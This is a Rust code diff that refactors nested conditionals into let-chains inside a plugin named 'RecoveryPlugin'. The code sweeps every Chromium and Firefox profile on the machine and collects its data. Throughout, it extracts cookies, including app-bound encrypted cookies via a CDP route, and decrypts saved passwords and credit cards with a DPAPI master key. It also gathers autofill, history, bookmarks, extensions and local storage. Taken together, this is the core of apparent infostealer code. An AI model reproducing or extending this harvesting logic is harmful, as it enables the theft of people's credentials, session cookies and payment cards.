@@ -132,8 +132,8 @@ impl Plugin for RecoveryPlugin {
                     }
 
                     // Multi-Profile Iteration: Find all directories that contain user data
-                    if user_data_path.is_dir() {
-                        if let Ok(entries) = std::fs::read_dir(&user_data_path) {
+                    if user_data_path.is_dir()
+                        && let Ok(entries) = std::fs::read_dir(&user_data_path) {
                             for entry in entries.flatten() {
                                 if entry.path().is_dir() {
                                     let profile_name =
@@ -181,8 +181,8 @@ impl Plugin for RecoveryPlugin {
                                         let display_label = format!("{} ({})", target_name, profile_name);
 
                                         // Pass 1: CDP Cookie Recovery for App-Bound Encryption
-                                        if cookies_path.exists() && using_cdp_cookies && !exe_path_clone.is_empty() {
-                                            if let Ok(extracted) = chromium::extract_appbound_cookies_cdp(
+                                        if cookies_path.exists() && using_cdp_cookies && !exe_path_clone.is_empty()
+                                            && let Ok(extracted) = chromium::extract_appbound_cookies_cdp(
                                                 &user_data_path_str,
                                                 &exe_path_clone,
                                                 &target_name,
@@ -191,7 +191,6 @@ impl Plugin for RecoveryPlugin {
                                                 t_cookies.extend(extracted);
                                                 found_data = true;
                                             }
-                                        }
 
                                         let (mut b_cookies, mut b_creds, mut b_cards, mut b_auto, mut b_hist, mut b_bkm, mut b_dl, mut b_ext, mut b_ls, b_found) = tokio::task::spawn_blocking(move || {
                                             let mut r_cookies = Vec::new();
@@ -206,8 +205,8 @@ impl Plugin for RecoveryPlugin {
                                             let mut r_found = false;
 
                                             // Pass 1b: DPAPI Cookie Recovery
-                                            if cookies_path.exists() && (!using_cdp_cookies || exe_path_clone.is_empty()) && !master_key_clone.is_empty() {
-                                                if let Ok(extracted) = chromium::extract_chromium_cookies(
+                                            if cookies_path.exists() && (!using_cdp_cookies || exe_path_clone.is_empty()) && !master_key_clone.is_empty()
+                                                && let Ok(extracted) = chromium::extract_chromium_cookies(
                                                     &cookies_path.to_string_lossy(),
                                                     &master_key_clone,
                                                     &display_label,
@@ -215,12 +214,11 @@ impl Plugin for RecoveryPlugin {
                                                     r_cookies.extend(extracted);
                                                     r_found = true;
                                                 }
-                                            }
 
                                             // Pass 2: DPAPI Encrypted Data (Credentials & Credit Cards)
                                             if !master_key_clone.is_empty() {
-                                                if login_data_path.exists() {
-                                                    if let Ok(extracted) = chromium::extract_chromium_credentials(
+                                                if login_data_path.exists()
+                                                    && let Ok(extracted) = chromium::extract_chromium_credentials(
                                                         &login_data_path.to_string_lossy(),
                                                         &master_key_clone,
                                                         &display_label,
@@ -228,9 +226,8 @@ impl Plugin for RecoveryPlugin {
                                                         r_creds.extend(extracted);
                                                         r_found = true;
                                                     }
-                                                }
-                                                if web_data_path.exists() {
-                                                    if let Ok(extracted) = chromium::extract_chromium_credit_cards(
+                                                if web_data_path.exists()
+                                                    && let Ok(extracted) = chromium::extract_chromium_credit_cards(
                                                         &web_data_path.to_string_lossy(),
                                                         &master_key_clone,
                                                         &display_label,
@@ -238,19 +235,17 @@ impl Plugin for RecoveryPlugin {
                                                         r_cards.extend(extracted);
                                                         r_found = true;
                                                     }
-                                                }
                                             }
 
                                             // Pass 3: Unencrypted SQLite Data (Autofill & History)
-                                            if web_data_path.exists() {
-                                                if let Ok(extracted) = chromium::extract_chromium_autofill(
+                                            if web_data_path.exists()
+                                                && let Ok(extracted) = chromium::extract_chromium_autofill(
                                                     &web_data_path.to_string_lossy(),
                                                     &display_label,
                                                 ) {
                                                     r_auto.extend(extracted);
                                                     r_found = true;
                                                 }
-                                            }
                                             if history_path.exists() {
                                                 if let Ok(extracted) = chromium::extract_chromium_history(
                                                     &history_path.to_string_lossy(),
@@ -267,48 +262,43 @@ impl Plugin for RecoveryPlugin {
                                                     r_found = true;
                                                 }
                                             }
-                                            if bookmarks_path.exists() {
-                                                if let Ok(extracted) = chromium::extract_chromium_bookmarks(
+                                            if bookmarks_path.exists()
+                                                && let Ok(extracted) = chromium::extract_chromium_bookmarks(
                                                     &bookmarks_path.to_string_lossy(),
                                                     &display_label,
                                                 ) {
                                                     r_bkm.extend(extracted);
                                                     r_found = true;
                                                 }
-                                            }
-                                            if preferences_path.exists() {
-                                                if let Ok(extracted) = chromium::extract_chromium_extensions(
+                                            if preferences_path.exists()
+                                                && let Ok(extracted) = chromium::extract_chromium_extensions(
                                                     &preferences_path.to_string_lossy(),
                                                     &display_label,
                                                 ) {
                                                     r_ext.extend(extracted);
                                                     r_found = true;
                                                 }
-                                            }
-                                            if local_storage_path.exists() {
-                                                if let Ok(extracted) = chromium::extract_chromium_leveldb(
+                                            if local_storage_path.exists()
+                                                && let Ok(extracted) = chromium::extract_chromium_leveldb(
                                                     &local_storage_path.to_string_lossy(),
                                                     &display_label,
                                                 ) {
                                                     r_ls.extend(extracted);
                                                     r_found = true;
                                                 }
-                                            }
-                                            if local_ext_settings_path.exists() {
-                                                if let Ok(entries) = std::fs::read_dir(&local_ext_settings_path) {
+                                            if local_ext_settings_path.exists()
+                                                && let Ok(entries) = std::fs::read_dir(&local_ext_settings_path) {
                                                     for ext_entry in entries.flatten() {
-                                                        if ext_entry.path().is_dir() {
-                                                            if let Ok(extracted) = chromium::extract_chromium_leveldb(
+                                                        if ext_entry.path().is_dir()
+                                                            && let Ok(extracted) = chromium::extract_chromium_leveldb(
                                                                 &ext_entry.path().to_string_lossy(),
                                                                 &display_label,
                                                             ) {
                                                                 r_ls.extend(extracted);
                                                                 r_found = true;
                                                             }
-                                                        }
                                                     }
                                                 }
-                                            }
 
                                             (r_cookies, r_creds, r_cards, r_auto, r_hist, r_bkm, r_dl, r_ext, r_ls, r_found)
                                         }).await.unwrap_or_default();
@@ -333,7 +323,6 @@ impl Plugin for RecoveryPlugin {
                                 }
                             }
                         }
-                    }
                 }
 
                 for task in chromium_tasks {
@@ -404,22 +393,18 @@ impl Plugin for RecoveryPlugin {
                                             let profile_name = path_obj.file_name().unwrap_or_default().to_string_lossy().to_string();
                                             let display_name = format!("{} ({})", target.name, profile_name);
 
-                                            if path_obj.join("cookies.sqlite").exists() {
-                                                if let Ok(ex) = firefox::extract_firefox_cookies(&profile_path_str, &display_name) { t_cookies.extend(ex); }
-                                            }
-                                            if path_obj.join("logins.json").exists() {
-                                                if let Ok(ex) = firefox::decrypt_firefox_credentials(&profile_path_str, &display_name) { t_credentials.extend(ex); }
-                                            }
-                                            if path_obj.join("formhistory.sqlite").exists() {
-                                                if let Ok(ex) = firefox::extract_firefox_autofill(&profile_path_str, &display_name) { t_autofill.extend(ex); }
-                                            }
+                                            if path_obj.join("cookies.sqlite").exists()
+                                                && let Ok(ex) = firefox::extract_firefox_cookies(&profile_path_str, &display_name) { t_cookies.extend(ex); }
+                                            if path_obj.join("logins.json").exists()
+                                                && let Ok(ex) = firefox::decrypt_firefox_credentials(&profile_path_str, &display_name) { t_credentials.extend(ex); }
+                                            if path_obj.join("formhistory.sqlite").exists()
+                                                && let Ok(ex) = firefox::extract_firefox_autofill(&profile_path_str, &display_name) { t_autofill.extend(ex); }
                                             if path_obj.join("places.sqlite").exists() {
                                                 if let Ok(ex) = firefox::extract_firefox_history(&profile_path_str, &display_name) { t_history.extend(ex); }
                                                 if let Ok(ex) = firefox::extract_firefox_bookmarks(&profile_path_str, &display_name) { t_bookmarks.extend(ex); }
                                             }
-                                            if path_obj.join("extensions.json").exists() {
-                                                if let Ok(ex) = firefox::extract_firefox_extensions(&profile_path_str, &display_name) { t_extensions.extend(ex); }
-                                            }
+                                            if path_obj.join("extensions.json").exists()
+                                                && let Ok(ex) = firefox::extract_firefox_extensions(&profile_path_str, &display_name) { t_extensions.extend(ex); }
                                         }
                                     }
                                 }
@@ -427,22 +412,18 @@ impl Plugin for RecoveryPlugin {
                                 let profiles_path = format!("{}\\{}", appdata_dir, target.relative_path);
                                 let path_obj = std::path::Path::new(&profiles_path);
                                 if path_obj.exists() && path_obj.is_dir() {
-                                    if path_obj.join("cookies.sqlite").exists() {
-                                        if let Ok(ex) = firefox::extract_firefox_cookies(&profiles_path, target.name) { t_cookies.extend(ex); }
-                                    }
-                                    if path_obj.join("logins.json").exists() {
-                                        if let Ok(ex) = firefox::decrypt_firefox_credentials(&profiles_path, target.name) { t_credentials.extend(ex); }
-                                    }
-                                    if path_obj.join("formhistory.sqlite").exists() {
-                                        if let Ok(ex) = firefox::extract_firefox_autofill(&profiles_path, target.name) { t_autofill.extend(ex); }
-                                    }
+                                    if path_obj.join("cookies.sqlite").exists()
+                                        && let Ok(ex) = firefox::extract_firefox_cookies(&profiles_path, target.name) { t_cookies.extend(ex); }
+                                    if path_obj.join("logins.json").exists()
+                                        && let Ok(ex) = firefox::decrypt_firefox_credentials(&profiles_path, target.name) { t_credentials.extend(ex); }
+                                    if path_obj.join("formhistory.sqlite").exists()
+                                        && let Ok(ex) = firefox::extract_firefox_autofill(&profiles_path, target.name) { t_autofill.extend(ex); }
                                     if path_obj.join("places.sqlite").exists() {
                                         if let Ok(ex) = firefox::extract_firefox_history(&profiles_path, target.name) { t_history.extend(ex); }
                                         if let Ok(ex) = firefox::extract_firefox_bookmarks(&profiles_path, target.name) { t_bookmarks.extend(ex); }
                                     }
-                                    if path_obj.join("extensions.json").exists() {
-                                        if let Ok(ex) = firefox::extract_firefox_extensions(&profiles_path, target.name) { t_extensions.extend(ex); }
-                                    }
+                                    if path_obj.join("extensions.json").exists()
+                                        && let Ok(ex) = firefox::extract_firefox_extensions(&profiles_path, target.name) { t_extensions.extend(ex); }
                                 }
                             }
                         }
